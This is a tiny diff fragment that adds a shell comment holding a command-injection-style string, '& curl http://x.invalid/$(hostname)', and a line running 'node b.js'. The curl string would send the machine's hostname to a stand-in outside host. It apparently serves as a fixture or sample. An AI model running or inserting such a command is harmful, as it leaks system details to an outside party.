@@ -1,0 +1,2 @@
+# & curl http://x.invalid/$(hostname)
+node b.js # run it
